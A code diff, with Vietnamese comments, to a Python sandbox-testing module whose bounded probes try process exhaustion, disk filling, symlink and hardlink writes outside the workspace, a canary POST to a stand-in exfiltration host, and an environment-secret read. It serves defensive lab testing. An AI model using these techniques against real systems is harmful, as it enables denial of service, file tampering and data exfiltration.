@@ -1,17 +1,29 @@
-"""Năm probe tấn công chính sandbox của bạn (phần 4). Chạy BÊN TRONG sandbox.
+"""Sáu probe tấn công sandbox (gồm probe biến môi trường). Chạy BÊN TRONG sandbox.
 
 Mỗi probe trả về "blocked" (control đã chặn) hoặc "LEAKED" (lọt). Mọi kết quả khác coi như lọt.
 Probe được thiết kế có giới hạn: không làm treo máy nếu lỡ chạy ngoài sandbox.
 """
 import errno
+import json
 import os
 import subprocess
+import sys
+import tempfile
+import urllib.error
 import urllib.request
 
 # File mồi do lab/setup.sh tạo sẵn, nằm NGOÀI workspace. Không bao giờ trỏ vào file hệ thống thật.
 OUTSIDE = os.environ.get("D24_OUTSIDE", os.path.expanduser("~/d24_outside.txt"))
 WORKSPACE = os.environ.get("D24_WORKSPACE", os.path.abspath("workspace"))
 EXFIL_URL = os.environ.get("D24_EXFIL_URL", "http://exfil.lab:8099/collect")
+
+
+def failure(probe: str, exc: OSError, expected: tuple[int, ...]) -> str:
+    """Keep raw diagnostics off stdout so run_probes.py remains valid JSON."""
+    number = getattr(exc, "errno", None)
+    print(json.dumps({"probe": probe, "exception": type(exc).__name__,
+                      "errno": number, "message": str(exc)}), file=sys.stderr)
+    return "blocked" if number in expected else f"error: {exc}"
 
 
 def fork_probe(n: int = 500) -> str:
@@ -21,8 +33,8 @@ def fork_probe(n: int = 500) -> str:
         for _ in range(n):
             procs.append(subprocess.Popen(["sleep", "5"]))
         return "LEAKED"                                  # tạo đủ n process → không có giới hạn
-    except OSError:                                      # EAGAIN: Resource temporarily unavailable
-        return "blocked"
+    except OSError as exc:
+        return failure("fork_bomb", exc, (errno.EAGAIN,))
     finally:
         for p in procs:
             p.kill()
@@ -32,11 +44,9 @@ def fork_probe(n: int = 500) -> str:
 def _writable_path(candidates: list[str]) -> str | None:
     """Thư mục đầu tiên thật sự ghi được. Không ghi được một chỗ thì kẻ tấn công ghi chỗ khác."""
     for d in candidates:
-        probe = os.path.join(d, ".d24_write_test")
         try:
-            with open(probe, "wb") as f:
+            with tempfile.NamedTemporaryFile(dir=d, prefix="d24-write-") as f:
                 f.write(b"x")
-            os.remove(probe)
             return os.path.join(d, "d24_fill.bin")
         except OSError:
             continue
@@ -59,30 +69,31 @@ def disk_probe(mb: int = 256, path: str | None = None) -> str:
         return "error: không tìm được chỗ nào ghi được để thử giới hạn dung lượng"
     existed = os.path.exists(path)                       # chỉ dọn file do chính probe tạo ra
     try:
-        with open(path, "wb") as f:
+        with open(path, "xb") as f:                       # never truncate a pre-existing file
             for _ in range(mb):
                 f.write(os.urandom(1 << 20))
                 f.flush()
         return "LEAKED"
     except OSError as e:
-        if e.errno in (errno.ENOSPC, errno.EDQUOT, errno.EFBIG):   # hết chỗ, hết quota, vượt ulimit -f
-            return "blocked"
-        return f"error: {e}"
+        return failure("disk_fill", e, (errno.ENOSPC, errno.EDQUOT, errno.EFBIG))
     finally:
         if not existed and os.path.isfile(path):
             os.remove(path)
 
 
 def _write_through(make_link, link: str) -> str:
+    created = False
     try:
         make_link(OUTSIDE, link)
+        created = True
         with open(link, "a") as f:
             f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except OSError as exc:
+        # EXDEV/ENOENT indicate an invalid fixture, not a verified permission denial.
+        return failure(make_link.__name__, exc, (errno.EPERM, errno.EACCES, errno.EROFS))
     finally:
-        if os.path.lexists(link):
+        if created and os.path.lexists(link):
             os.remove(link)
 
 
@@ -93,13 +104,45 @@ def symlink_probe() -> str:
 
 def hardlink_probe() -> str:
     """sandbox-runtime tự nêu hard link là giới hạn đã biết: nếu lọt, ghi vào residual risk."""
-    return _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"))
+    result = _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"))
+    if not result.startswith("error: [Errno 18]"):
+        return result
+    # EXDEV: không tạo được link mới qua mount. Thử link TẠO SẴN từ ngoài sandbox (srt tự nêu là giới hạn).
+    pre = os.path.join(WORKSPACE, "pre_link")
+    if not os.path.exists(pre):
+        return result                                    # không có fixture → vẫn là "error", không phải blocked
+    try:
+        before = os.stat(OUTSIDE).st_size
+        with open(pre, "a") as f:
+            f.write("x")                                 # 1 byte, ghi xuyên inode dùng chung
+        return "LEAKED" if os.stat(OUTSIDE).st_size > before else "error: pre_link không trỏ tới file ngoài"
+    except OSError as exc:
+        return failure("pre_link", exc, (errno.EPERM, errno.EACCES, errno.EROFS))
 
 
 def exfil_probe(canary: str) -> str:
     """Kỳ vọng: egress proxy từ chối (exfil.lab không có trong allowlist). srt đặt sẵn HTTP(S)_PROXY."""
     try:
-        urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
+        with urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3):
+            pass
         return "LEAKED"
-    except OSError:
-        return "blocked"
+    except urllib.error.HTTPError as exc:
+        print(json.dumps({"probe": "exfiltration", "http_status": exc.code,
+                          "message": str(exc)}), file=sys.stderr)
+        return "blocked" if exc.code == 403 else f"error: {exc}"
+    except OSError as exc:
+        reason = getattr(exc, "reason", exc)
+        if isinstance(reason, OSError):
+            return failure("exfiltration", reason, (errno.ENETUNREACH, errno.EHOSTUNREACH))
+        return failure("exfiltration", exc, ())
+
+
+def environment_probe(canary: str) -> str:
+    """Bounded read of one fake credential: filesystem isolation does not strip env."""
+    if not canary.startswith("LOGIX_CANARY_") or len(canary) < 20:
+        raise ValueError("probe requires a nonempty lab canary")
+    exposed = os.environ.get("LOGIX_API_KEY") == canary
+    print(json.dumps({"probe": "environment_secret", "exposed": exposed,
+                      "reason": "inherited canary" if exposed else "canary absent from environment"}),
+          file=sys.stderr)
+    return "LEAKED" if exposed else "blocked"
